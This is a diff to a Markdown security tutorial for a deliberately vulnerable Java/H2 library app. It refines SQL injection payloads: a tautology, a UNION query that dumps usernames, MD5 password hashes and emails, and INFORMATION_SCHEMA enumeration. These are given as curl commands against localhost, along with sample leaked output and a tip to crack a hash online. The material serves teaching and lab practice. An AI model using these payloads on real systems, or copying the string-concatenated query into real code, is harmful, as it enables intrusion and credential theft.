@@ -1112,9 +1112,12 @@ return bookService.searchByTitle(title);
 `BookService.searchByTitle("1984")` builds a **native SQL query** (this is the vulnerable code):
 
 ```java
-String sql = "SELECT * FROM books WHERE title LIKE '%" + title + "%'";
-// Resulting SQL: SELECT * FROM books WHERE title LIKE '%1984%'
+String sql = "SELECT id, title, author, isbn, available FROM books WHERE title LIKE '%" + title + "%'";
+// Resulting SQL: SELECT id, title, author, isbn, available FROM books WHERE title LIKE '%1984%'
 ```
+
+> **Why explicit columns instead of `SELECT *`?**  
+> Hibernate 6 generates table DDL with columns in a different order than the Java field declaration (it uses its own internal ordering). Using `SELECT *` would return columns in DDL order, making UNION-based SQL injection attacks fail with a type-mismatch error. By listing the columns explicitly the order is always `id, title, author, isbn, available` — matching the `Book` entity and allowing the exploit to work correctly for educational purposes.
 
 It then sends this query to the database via JPA's `EntityManager`:
 
@@ -1846,8 +1849,8 @@ DELETE FROM users WHERE id = 1;  -- Delete
 When user input is directly concatenated into SQL queries:
 
 ```java
-// VULNERABLE CODE
-String sql = "SELECT * FROM books WHERE title LIKE '%" + userInput + "%'";
+// VULNERABLE CODE (actual code in BookService.java)
+String sql = "SELECT id, title, author, isbn, available FROM books WHERE title LIKE '%" + userInput + "%'";
 ```
 
 An attacker can break out of the string context and inject their own SQL.
@@ -1870,7 +1873,7 @@ SELECT * FROM books WHERE title LIKE '%' OR '1'='1%'
 
 ```powershell
 # URL-encoded version (necessary for special characters in URLs)
-curl "http://localhost:8080/api/books/search?title=%27%20OR%20%271%27%3D%271"
+curl "http://localhost:8080/api/books/search?title=%27%20OR%20%271%27%3D%271%27"
 ```
 
 ---
@@ -1885,24 +1888,44 @@ curl "http://localhost:8080/api/books/search?title=%27%20OR%20%271%27%3D%271"
 
 **Attack Query**:
 ```
-' UNION SELECT id, username, password, email, true FROM users--
+' UNION SELECT id,username,password,email,true FROM users-- 
 ```
 
-**Explanation**:
-- `'` closes the original string
-- `UNION SELECT` combines with a new query
-- We select from `users` table instead of `books`
-- `--` comments out the rest of the original query
+> ⚠️ **Important — `-- ` (dash-dash-SPACE)**: H2 treats `--` as a single-line comment only up to the end of the line or end of the string. Always add a trailing space so the closing `%'` from the original query template is safely ignored. Without it H2 may raise a type-conversion error.
+
+**Why the columns align**:
+
+| Position | `books` column | Type | ← | `users` column | Type |
+|----------|---------------|------|---|----------------|------|
+| 1 | `id` | BIGINT | ← | `id` | BIGINT ✓ |
+| 2 | `title` | VARCHAR | ← | `username` | VARCHAR ✓ |
+| 3 | `author` | VARCHAR | ← | `password` | VARCHAR ✓ |
+| 4 | `isbn` | VARCHAR | ← | `email` | VARCHAR ✓ |
+| 5 | `available` | BOOLEAN | ← | `true` (literal) | BOOLEAN ✓ |
 
 ```powershell
-# Full attack command
-curl "http://localhost:8080/api/books/search?title=%27%20UNION%20SELECT%20id%2Cusername%2Cpassword%2Cemail%2Ctrue%20FROM%20users--"
+# Full attack command (trailing %20 = the required space after --)
+curl "http://localhost:8080/api/books/search?title=%27%20UNION%20SELECT%20id%2Cusername%2Cpassword%2Cemail%2Ctrue%20FROM%20users--%20"
 ```
 
-**Expected Result**: User credentials appear as if they were books:
-- `title` field contains usernames
-- `author` field contains password hashes
-- `isbn` field contains email addresses
+**Expected Result**: The JSON mixes real books with user rows. User rows have:
+- `title` → username (`admin`, `mario`, `lucia`, `guest`, `superadmin`)
+- `author` → MD5 password hash (`0192023a7bbd73250516f069df18b500` = `admin123`)
+- `isbn` → email address (`admin@biblioteca.it`, …)
+
+Example response snippet:
+```json
+[
+  {"id":1,"title":"The Name of the Rose","author":"Umberto Eco","isbn":"978-88-452-9212-1","available":true},
+  {"id":2,"title":"1984","author":"George Orwell","isbn":"978-88-04-66865-5","available":true},
+  {"id":1,"title":"admin","author":"0192023a7bbd73250516f069df18b500","isbn":"admin@biblioteca.it","available":true},
+  {"id":2,"title":"mario","author":"7c6a180b36896a65c3f09c95e59fef7c","isbn":"mario.rossi@email.it","available":true},
+  {"id":3,"title":"lucia","author":"2e04df4e081de0d7b831fcf49fba1f95","isbn":"lucia.bianchi@email.it","available":true},
+  {"id":4,"title":"guest","author":"084e0343a0486ff05530df6c705c8bb4","isbn":"guest@biblioteca.it","available":true}
+]
+```
+
+> **Take the hash to CrackStation.net**: paste `0192023a7bbd73250516f069df18b500` and get `admin123` back instantly — demonstrating A02 (MD5) chained with A03 (SQL Injection).
 
 ---
 
@@ -1911,7 +1934,8 @@ curl "http://localhost:8080/api/books/search?title=%27%20UNION%20SELECT%20id%2Cu
 **Concept**: `INFORMATION_SCHEMA` is a special database containing metadata about all tables and columns.
 
 ```powershell
-curl "http://localhost:8080/api/books/search?title=%27%20UNION%20SELECT%201%2CTABLE_NAME%2CCOLUMN_NAME%2C%27x%27%2Ctrue%20FROM%20INFORMATION_SCHEMA.COLUMNS--"
+# Trailing %20 (space) after -- is required for H2
+curl "http://localhost:8080/api/books/search?title=%27%20UNION%20SELECT%201%2CTABLE_NAME%2CCOLUMN_NAME%2C%27x%27%2Ctrue%20FROM%20INFORMATION_SCHEMA.COLUMNS--%20"
 ```
 
 **Expected Result**: Complete database structure revealed, enabling further targeted attacks.
